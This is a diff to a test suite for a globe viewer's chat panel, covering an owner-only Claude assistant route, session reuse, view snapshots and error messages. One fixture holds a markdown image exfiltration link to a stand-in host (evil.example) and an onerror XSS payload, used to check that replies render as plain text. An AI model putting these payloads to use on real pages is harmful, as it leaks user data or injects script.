@@ -1071,7 +1071,8 @@ def test_panel_uses_the_pages_markup_and_shows_the_health_line(fx: dict[str, Any
         const body = panel.children[1];
         const first = { cls: panel.className, h3: h3.tagName, body: body.className,
                         health: h.text(t.mount, 'agentpanel-health')[0],
-                        get: h.calls[0], styles: document.head.children.length };
+                        status: h.calls[0], get: h.calls[1],
+                        styles: document.head.children.length };
         h3.dispatch('click', {});
         const collapsed = panel.classList.contains('collapsed');
         h3.dispatch('click', {});
@@ -1084,6 +1085,9 @@ def test_panel_uses_the_pages_markup_and_shows_the_health_line(fx: dict[str, Any
     assert "panel" in out["first"]["cls"].split()
     assert out["first"]["h3"] == "H3" and out["first"]["body"] == "panel-body"
     assert out["first"]["health"] == "Answers from ollama (llama3.1:8b)."
+    # The assistant's status is asked first; with no such route the agent answers.
+    assert out["first"]["status"] == {
+        "url": "http://srv/api/assistant/status", "method": "GET", "body": None}
     assert out["first"]["get"] == {"url": "http://srv/agent/health", "method": "GET", "body": None}
     assert out["first"]["styles"] == 1
     assert out["collapsed"] is True and out["reopened"] is True
@@ -1251,7 +1255,8 @@ def test_a_failing_request_keeps_the_message_and_frees_the_input(fx: dict[str, A
                  errors: h.text(t.mount, 'agentpanel-error'),
                  enabled: !sendBtn().disabled,
                  retry: h.all(t.mount, 'agentpanel-retry').length,
-                 healthReads: h.calls.filter(function (c) { return c.method === 'GET'; }).length };
+                 healthReads: h.calls.filter(function (c) {
+                   return c.method === 'GET' && c.url.endsWith('/agent/health'); }).length };
         """,
         fx,
         chatRoute={"status": 502, "body": fx["providers_failed_502"]["body"]},
@@ -1540,3 +1545,519 @@ def test_microphone_button_dictates_into_the_input_when_the_browser_can() -> Non
     assert out["dictated"] == "show the space station"
     assert out["value"] == "first part second part"
     assert "Microphone" in out["status"]
+
+
+# --- The owner's Claude (Task A3) --------------------------------------------
+#
+# Fixtures come from the real assistant route (sda.routes.assistant) on a bare
+# app, with run_turn and probe replaced so no CLI runs. The owner cases override
+# the owner dependencies the same way tests/test_assistant_route.py does;
+# TestClient's own peer ("testclient") is refused, which gives the real refusal.
+
+KANO = {"latitude_deg": 12.0022, "longitude_deg": 8.592, "label": "Kano, Nigeria"}
+KANO_REPLY = (
+    "Flying you to Kano. From my own general knowledge: Kano is one of the oldest "
+    "cities in West Africa, known for its ancient walls and the Kurmi market."
+)
+HOSTILE_REPLY = (
+    "Look ![leak](http://evil.example/p.png?d=secret) and <img src=x onerror=alert(1)> "
+    "[click](http://evil.example)"
+)
+
+
+def _assistant_fixtures() -> dict[str, Any]:
+    from sda.claudecode import OVERAGE_MESSAGE, PLAN_LIMIT_MESSAGE, PlanLimitError, Turn
+    from sda.owner_gate import require_owner
+    from sda.routes import assistant
+
+    store = _demo_store()
+    out: dict[str, Any] = {}
+    seen: list[dict[str, Any]] = []
+    with pytest.MonkeyPatch.context() as mp:
+        mp.setattr(assistant, "_live_store", lambda: store)
+        assistant.clear_sessions()
+        app = FastAPI()
+        app.include_router(assistant.router)
+        stranger = TestClient(app)
+
+        def answer(path: str, client: TestClient, **kw: Any) -> dict[str, Any]:
+            res = client.request(kw.pop("method", "GET"), path, **kw)
+            return {"status": res.status_code, "body": res.json()}
+
+        mp.setattr(assistant, "probe", lambda: {"cli": True, "version": "2.1.0"})
+        out["status_refused"] = answer("/api/assistant/status", stranger)
+        out["chat_refused"] = answer("/api/assistant/chat", stranger, method="POST",
+                                     json={"message": "hi"})
+
+        app.dependency_overrides[require_owner] = lambda: None
+        app.dependency_overrides[assistant.owner_refusal] = lambda: None
+        owner = TestClient(app)
+        out["status_available"] = answer("/api/assistant/status", owner)
+        mp.setattr(assistant, "probe", lambda: {"cli": False, "version": ""})
+        out["status_missing"] = answer("/api/assistant/status", owner)
+        mp.setattr(assistant, "probe", lambda: {"cli": True, "version": "2.1.0"})
+
+        def fake_turn(result: Any) -> None:
+            def run(content: list[dict[str, Any]], **kwargs: Any) -> Any:
+                seen.append({"content": content})
+                if isinstance(result, Exception):
+                    raise result
+                return result
+            mp.setattr(assistant, "run_turn", run)
+
+        fake_turn(Turn(
+            text=KANO_REPLY,
+            tool_uses=[{"id": "toolu_1", "name": "mcp__vantage__fly_to", "input": dict(KANO)}],
+            tool_results=[{"tool_use_id": "toolu_1", "is_error": False}],
+            model="claude-haiku-4-5",
+        ))
+        out["kano"] = answer("/api/assistant/chat", owner, method="POST",
+                             json={"message": "Take me to Kano"})
+        fake_turn(Turn(text=HOSTILE_REPLY, model="claude-haiku-4-5"))
+        out["hostile"] = answer("/api/assistant/chat", owner, method="POST",
+                                json={"message": "hi"})
+        fake_turn(PlanLimitError(PLAN_LIMIT_MESSAGE))
+        out["plan_limit"] = answer("/api/assistant/chat", owner, method="POST",
+                                   json={"message": "hi"})
+        fake_turn(PlanLimitError(OVERAGE_MESSAGE))
+        out["overage"] = answer("/api/assistant/chat", owner, method="POST",
+                                json={"message": "hi"})
+        assistant._turn_lock.acquire()
+        try:
+            out["busy"] = answer("/api/assistant/chat", owner, method="POST",
+                                 json={"message": "hi"})
+        finally:
+            assistant._turn_lock.release()
+        assistant.clear_sessions()
+    out["messages"] = {"plan_limit": PLAN_LIMIT_MESSAGE, "overage": OVERAGE_MESSAGE}
+    return out
+
+
+@pytest.fixture(scope="module")
+def afx() -> dict[str, Any]:
+    return _assistant_fixtures()
+
+
+_ABOOT = r"""
+  const fx = h.input.afx;
+  const t = h.makeCtx(h.input.ctx || {});
+  h.routes['GET /api/assistant/status'] = () => (h.input.statusRoute || fx.status_available);
+  h.routes['POST /api/assistant/chat'] = () => (h.input.chatRoute || fx.kano);
+  h.routes['GET /agent/health'] = () => h.input.health;
+  h.routes['POST /agent/chat'] = () => h.input.agentChat;
+  // An offscreen canvas that records how it was drawn and says so in its data URL.
+  const drawn = [];
+  const make = document.createElement;
+  document.createElement = function (tag) {
+    if (tag !== 'canvas') return make(tag);
+    const c = { width: 0, height: 0,
+      getContext: function () { return { drawImage: function (src, x, y, w, hh) {
+        drawn.push({ from: src.width, w: w, h: hh }); } }; },
+      toDataURL: function (type, q) {
+        return 'data:image/jpeg;base64,' +
+          Buffer.from(c.width + 'x' + c.height + '@' + q).toString('base64'); } };
+    return c;
+  };
+  P.init(t.ctx);
+  const sendBtn = () => h.one(t.mount, 'agentpanel-send');
+  const lookBtn = () => h.one(t.mount, 'agentpanel-look');
+  const box = () => h.one(t.mount, 'agentpanel-input');
+  const ask = (text) => { h.type(box(), text); h.key(box(), 'Enter'); };
+  const idle = () => h.waitFor(() => !sendBtn().disabled);
+  const ready = () => h.waitFor(() => !/^Checking/.test(h.text(t.mount, 'agentpanel-health')[0]));
+"""
+
+
+def _adom(scenario: str, afx: dict[str, Any], fx: dict[str, Any] | None = None,
+          **extra: Any) -> Any:
+    data: dict[str, Any] = {"afx": afx, **extra}
+    if fx is not None:
+        data.setdefault("health", fx["health_ready"])
+        data.setdefault("agentChat", fx["success"])
+    return run_dom(_ABOOT + scenario, data)
+
+
+def test_assistant_fixtures_are_what_the_route_really_says(afx: dict[str, Any]) -> None:
+    from sda.claudecode import NOT_SIGNED_IN_MESSAGE
+    from sda.owner_gate import REFUSAL
+
+    assert afx["status_available"]["body"] == {
+        "available": True, "backend": "claude-code", "reason": ""}
+    assert afx["status_missing"]["body"]["reason"] == NOT_SIGNED_IN_MESSAGE
+    assert afx["status_refused"]["body"] == {
+        "available": False, "backend": None, "reason": REFUSAL}
+    assert afx["chat_refused"]["status"] == 403
+    assert afx["kano"]["status"] == 200 and len(afx["kano"]["body"]["actions"]) == 1
+    assert afx["plan_limit"]["status"] == 503 and afx["busy"]["status"] == 429
+
+
+def test_backend_prefers_claude_code_when_available(
+    afx: dict[str, Any], fx: dict[str, Any]
+) -> None:
+    out = _adom(
+        """
+        await ready();
+        const before = { backend: P.backend(), title: t.mount.children[0].children[0].textContent,
+                         health: h.text(t.mount, 'agentpanel-health')[0],
+                         look: lookBtn().hidden };
+        ask('Take me to Kano');
+        await idle();
+        return { before, posts: h.posts(), gets: h.calls.filter((c) => c.method === 'GET')
+                   .map((c) => c.url),
+                 answers: h.text(t.mount, 'agentpanel-answer'),
+                 tools: h.text(t.mount, 'agentpanel-tool'),
+                 actions: h.text(t.mount, 'agentpanel-action'),
+                 meta: h.text(t.mount, 'agentpanel-meta'),
+                 flights: t.rec.flights, intel: t.rec.intel };
+        """,
+        afx, fx,
+        ctx={"simNow": None},
+    )
+    assert out["before"]["backend"] == "claude-code"
+    assert out["before"]["title"] == "Claude (your plan)"
+    assert "your own plan" in out["before"]["health"]
+    assert out["before"]["look"] is False
+    assert out["gets"] == ["http://srv/api/assistant/status"]   # the agent is never asked
+    assert len(out["posts"]) == 1
+    post = out["posts"][0]
+    assert post["url"] == "http://srv/api/assistant/chat"
+    assert post["body"]["message"] == "Take me to Kano"
+    assert "session_id" not in post["body"] and "image" not in post["body"]
+    assert set(post["body"]["view"]) == {
+        "lat", "lon", "height_m", "heading_deg", "pitch_deg", "time_iso"}
+    assert out["answers"] == [KANO_REPLY]
+    assert out["tools"] == ["fly_to(latitude_deg=12.0022, longitude_deg=8.592, label=Kano, "
+                            "Nigeria)"]
+    assert out["actions"] == ["Fly to Kano, Nigeria (12.0022, 8.592)"]
+    assert out["meta"][0].startswith("Claude Code / claude-haiku-4-5, ")
+    assert len(out["flights"]) == 1
+    assert out["flights"][0]["destination"]["lat"] == 12.0022
+    assert out["intel"] == ["Claude: Fly to Kano, Nigeria (12.0022, 8.592)"]
+
+
+def test_follow_up_to_claude_reuses_its_session(afx: dict[str, Any]) -> None:
+    out = _adom(
+        """
+        await ready();
+        ask('one'); await idle();
+        ask('two'); await idle();
+        return h.posts().map((p) => p.body);
+        """,
+        afx,
+    )
+    assert "session_id" not in out[0]
+    assert out[1]["session_id"] == afx["kano"]["body"]["session_id"]
+    assert out[1]["message"] == "two"
+
+
+def test_owner_without_claude_code_keeps_the_agent_and_says_why(
+    afx: dict[str, Any], fx: dict[str, Any]
+) -> None:
+    from sda.claudecode import NOT_SIGNED_IN_MESSAGE
+
+    out = _adom(
+        """
+        await ready();
+        ask('show me the ISS'); await idle();
+        return { backend: P.backend(), note: h.text(t.mount, 'agentpanel-claude-note')[0],
+                 title: t.mount.children[0].children[0].textContent,
+                 health: h.text(t.mount, 'agentpanel-health')[0],
+                 look: lookBtn().hidden, url: h.posts()[0].url };
+        """,
+        afx, fx,
+        statusRoute=afx["status_missing"],
+    )
+    assert out["backend"] == "agent"
+    assert NOT_SIGNED_IN_MESSAGE in out["note"]
+    assert out["title"] == "Agent"
+    assert out["health"] == "Answers from ollama (llama3.1:8b)."
+    assert out["look"] is True
+    assert out["url"] == "http://srv/agent/chat"
+
+
+def test_anyone_but_the_owner_sees_the_refusal_and_no_chat_box(
+    afx: dict[str, Any], fx: dict[str, Any]
+) -> None:
+    from sda.owner_gate import REFUSAL
+
+    out = _adom(
+        """
+        await ready();
+        ask('let me use your Claude');
+        await h.wait(30);
+        const hidden = ['agentpanel-input', 'agentpanel-send', 'agentpanel-log',
+                        'agentpanel-starters'].map((c) => h.one(t.mount, c).parentNode.hidden ||
+                                                          h.one(t.mount, c).hidden);
+        return { backend: P.backend(), health: h.text(t.mount, 'agentpanel-health')[0],
+                 hidden, posts: h.posts().length,
+                 gets: h.calls.map((c) => c.url), focus: P.focus() };
+        """,
+        afx, fx,
+        statusRoute=afx["status_refused"],
+    )
+    assert out["backend"] == "none"
+    assert out["health"] == REFUSAL
+    assert all(out["hidden"])
+    assert out["posts"] == 0
+    assert out["gets"] == ["http://srv/api/assistant/status"]
+    assert out["focus"] is False
+
+
+def test_static_build_never_calls_assistant() -> None:
+    out = run_dom(
+        """
+        const t = h.makeCtx({ isStatic: true });
+        P.init(t.ctx);
+        await h.wait(30);
+        return { calls: h.calls.length, backend: P.backend(), snap: P.snapshot(),
+                 view: P.viewContext() };
+        """,
+        {},
+    )
+    assert out == {"calls": 0, "backend": "none", "snap": "", "view": None}
+
+
+def test_view_context_fields() -> None:
+    pure = run_js(
+        """
+        return [
+          P.buildViewContext({ camera: { latitude: 12.0022 * Math.PI / 180,
+                                         longitude: 8.592 * Math.PI / 180, height: 25000.04 },
+                               heading: -Math.PI / 2, pitch: -Math.PI / 4,
+                               time: new Date('2026-11-23T12:00:00Z') }),
+          P.buildViewContext({ camera: null }),
+          P.buildViewContext({ camera: { latitude: 0, longitude: 3.5 * Math.PI, height: 1 } })
+        ];
+        """
+    )
+    assert pure[0] == {"lat": 12.0022, "lon": 8.592, "height_m": 25000.0,
+                       "heading_deg": 270.0, "pitch_deg": -45.0,
+                       "time_iso": "2026-11-23T12:00:00.000Z"}
+    assert pure[1] is None
+    assert -180 <= pure[2]["lon"] <= 180 and pure[2]["pitch_deg"] == -90.0
+
+    live = run_dom(
+        """
+        const t = h.makeCtx({ simNow: function () { return new Date('2030-01-02T03:04:05Z'); } });
+        t.ctx.viewer.camera.heading = Math.PI;
+        t.ctx.viewer.camera.pitch = -0.5;
+        h.routes['GET /api/assistant/status'] = () => h.input.status;
+        P.init(t.ctx);
+        return P.viewContext();
+        """,
+        {"status": {"status": 200, "body": {"available": True, "backend": "claude-code",
+                                            "reason": ""}}},
+    )
+    assert set(live) == {"lat", "lon", "height_m", "heading_deg", "pitch_deg", "time_iso"}
+    assert live["lat"] == 30.0 and live["lon"] == -60.0 and live["height_m"] == 9000000.0
+    assert live["heading_deg"] == 180.0 and live["pitch_deg"] == -28.6
+    assert live["time_iso"] == "2030-01-02T03:04:05.000Z"
+
+
+def test_view_context_is_accepted_by_the_route(monkeypatch: pytest.MonkeyPatch) -> None:
+    from sda.claudecode import Turn
+    from sda.owner_gate import require_owner
+    from sda.routes import assistant
+
+    body = run_js(
+        """
+        const view = P.buildViewContext({ camera: { latitude: 0.2, longitude: -3.0,
+                                                    height: 1500 }, heading: 7, pitch: -1.2,
+                                          time: new Date('2026-11-23T00:00:00Z') });
+        return P.buildAssistantBody({ sessionId: null }, '  what is this  ', view,
+                                    'data:image/jpeg;base64,QUJD');
+        """
+    )
+    seen: list[list[dict[str, Any]]] = []
+
+    def run(content: list[dict[str, Any]], **kwargs: Any) -> Turn:
+        seen.append(content)
+        return Turn(text="ok", model="m")
+
+    monkeypatch.setattr(assistant, "run_turn", run)
+    monkeypatch.setattr(assistant, "probe", lambda: {"cli": True, "version": "x"})
+    app = FastAPI()
+    app.include_router(assistant.router)
+    app.dependency_overrides[require_owner] = lambda: None
+    response = TestClient(app).post("/api/assistant/chat", json=body)
+    assistant.clear_sessions()
+    assert response.status_code == 200, response.text
+    assert body["message"] == "what is this"
+    text = seen[0][0]["text"]
+    assert text.splitlines()[-1].startswith("Camera: lat 11.45916, lon -171.88734, height 1500 m")
+    assert seen[0][1]["type"] == "image"
+
+
+def test_snapshot_downscales() -> None:
+    out = run_dom(
+        """
+        const order = [];
+        const big = { width: 2560, height: 1440,
+          toDataURL: function () {
+            order.push('read-full'); return 'data:image/jpeg;base64,QQ=='; } };
+        const t = h.makeCtx({});
+        t.ctx.viewer.scene = { canvas: big };
+        t.ctx.viewer.render = function () { order.push('render'); };
+        const made = [];
+        const make = document.createElement;
+        document.createElement = function (tag) {
+          if (tag !== 'canvas') return make(tag);
+          const c = { width: 0, height: 0,
+            getContext: function () { return { drawImage: function (src, x, y, w, hh) {
+              order.push('draw'); made.push({ src: src.width, w: w, h: hh }); } }; },
+            toDataURL: function (type, q) { order.push('read-small');
+              return 'data:image/jpeg;base64,' +
+                Buffer.from(c.width + 'x' + c.height + '@' + q + ' ' + type)
+                  .toString('base64'); } };
+          return c;
+        };
+        h.routes['GET /api/assistant/status'] = () => h.input.status;
+        P.init(t.ctx);
+        const url = P.snapshot();
+        const small = P.snapshot(640);
+        big.width = 800; big.height = 600;
+        const keep = P.snapshot();
+        const decode = (u) => Buffer.from(u.split(',')[1], 'base64').toString();
+        return { url: decode(url), small: decode(small), made, order, keep };
+        """,
+        {"status": {"status": 200, "body": {"available": True, "backend": "claude-code",
+                                            "reason": ""}}},
+    )
+    assert out["url"] == "1280x720@0.8 image/jpeg"
+    assert out["small"] == "640x360@0.8 image/jpeg"
+    assert out["made"][0] == {"src": 2560, "w": 1280, "h": 720}
+    assert out["order"][:3] == ["render", "draw", "read-small"]
+    assert out["keep"] == "data:image/jpeg;base64,QQ=="   # narrow enough: read as it is
+    assert out["order"][-2:] == ["render", "read-full"]
+
+
+def test_snapshot_too_large_for_the_route_steps_down_or_gives_up() -> None:
+    out = run_js(
+        """
+        const doc = { createElement: function () {
+          const c = { width: 0, height: 0,
+            getContext: function () { return { drawImage: function () {} }; },
+            toDataURL: function (type, q) {
+              const size = c.width >= 1280 ? 2100000 : 1000;
+              return 'data:image/jpeg;base64,' + 'A'.repeat(size); } };
+          return c; } };
+        const canvas = { width: 2560, height: 1440 };
+        const huge = { width: 2560, height: 1440, toDataURL: function () {
+          return 'data:image/jpeg;base64,' + 'A'.repeat(3000000); } };
+        return { stepped: P.snapshotCanvas(canvas, 1280, doc).length,
+                 none: P.snapshotCanvas({ width: 0, height: 0 }, 1280, doc),
+                 tooBig: P.snapshotCanvas({ width: 1000, height: 10,
+                   toDataURL: huge.toDataURL }, 1280, doc) };
+        """
+    )
+    assert out["stepped"] == len("data:image/jpeg;base64,") + 1000
+    assert out["none"] == ""
+    assert out["tooBig"].startswith("data:image/jpeg;base64,")  # half width redrawn small
+
+
+def test_look_sends_a_picture_with_the_default_question(afx: dict[str, Any]) -> None:
+    out = _adom(
+        """
+        t.ctx.viewer.scene = { canvas: { width: 1920, height: 1080 } };
+        t.ctx.viewer.render = function () {};
+        await ready();
+        lookBtn().dispatch('click', {});
+        await idle();
+        h.type(box(), 'Which river is this?');
+        lookBtn().dispatch('click', {});
+        await idle();
+        return { bodies: h.posts().map((p) => ({ message: p.body.message,
+                                                image: p.body.image.slice(0, 23),
+                                                size: Buffer.from(p.body.image.split(',')[1],
+                                                                  'base64').toString() })),
+                 users: h.text(t.mount, 'agentpanel-user'), box: box().value };
+        """,
+        afx,
+    )
+    assert [b["message"] for b in out["bodies"]] == ["What am I looking at?",
+                                                    "Which river is this?"]
+    assert all(b["image"] == "data:image/jpeg;base64," for b in out["bodies"])
+    assert out["bodies"][0]["size"] == "1280x720@0.8"
+    assert out["users"] == ["What am I looking at? [with a picture of the view]",
+                            "Which river is this? [with a picture of the view]"]
+    assert out["box"] == ""
+
+
+def test_look_says_so_when_the_view_cannot_be_captured(afx: dict[str, Any]) -> None:
+    out = _adom(
+        """
+        await ready();
+        lookBtn().dispatch('click', {});
+        await h.wait(20);
+        return { posts: h.posts().length, status: h.text(t.mount, 'agentpanel-status')[0] };
+        """,
+        afx,
+    )
+    assert out["posts"] == 0
+    assert out["status"] == "The globe view could not be captured, so nothing was sent."
+
+
+@pytest.mark.parametrize("case", ["plan_limit", "overage", "busy", "chat_refused"])
+def test_assistant_failures_show_the_servers_sentence(afx: dict[str, Any], case: str) -> None:
+    out = _adom(
+        """
+        await ready();
+        ask('hi'); await idle();
+        return { errors: h.text(t.mount, 'agentpanel-error'),
+                 health: h.text(t.mount, 'agentpanel-health')[0],
+                 retry: h.all(t.mount, 'agentpanel-retry').length };
+        """,
+        afx,
+        chatRoute=afx[case],
+    )
+    detail = afx[case]["body"]["detail"]
+    assert out["errors"][0].startswith(detail)
+    assert out["retry"] == 1
+    if afx[case]["status"] == 503:
+        assert out["health"] == detail   # the status line never looks ready when it is not
+    if case == "overage":
+        assert "Nothing was charged" not in out["errors"][0]
+
+
+def test_claude_reply_is_text_never_markup(afx: dict[str, Any]) -> None:
+    out = _adom(
+        """
+        await ready();
+        ask('hi'); await idle();
+        const tags = [];
+        h.walk(t.mount, (e) => tags.push(e.tagName));
+        return { answers: h.text(t.mount, 'agentpanel-answer'), tags };
+        """,
+        afx,
+        chatRoute=afx["hostile"],
+    )
+    assert out["answers"] == [
+        'Look image "leak" (http://evil.example/p.png?d=secret) and '
+        "<img src=x onerror=alert(1)> click (http://evil.example)"]
+    assert not {"IMG", "A", "IFRAME", "SCRIPT"} & set(out["tags"])
+
+
+def test_reply_markdown_marks_are_taken_out_of_the_text() -> None:
+    out = run_js(
+        r'''
+        return P.tidyReply('## Kano\n- **Camera:** 12 N, `8.59` E\n' +
+                           'See [OSM](https://osm.org/x "t") or https://a.b and ![](u)');
+        '''
+    )
+    assert out == ("Kano\n- Camera: 12 N, 8.59 E\n"
+                   "See OSM (https://osm.org/x) or https://a.b and image (u)")
+
+
+def test_actions_go_through_one_table() -> None:
+    out = run_js(
+        """
+        return { types: Object.keys(P.ACTION_TYPES),
+                 known: P.extractActions({ actions: [{ type: 'fly_to', latitude_deg: 1,
+                   longitude_deg: 2 }, { type: 'teleport', id: 'x', on: true }] }).length,
+                 words: P.describeAnyAction({ type: 'fly_to', latitude_deg: 1,
+                                              longitude_deg: 2 }) };
+        """
+    )
+    # A4 added set_layer, set_basemap, set_time, look and show_route to the same table.
+    assert out == {"types": ["fly_to", "set_layer", "set_basemap", "set_time", "look",
+                             "show_route"], "known": 1, "words": "Fly to 1, 2"}
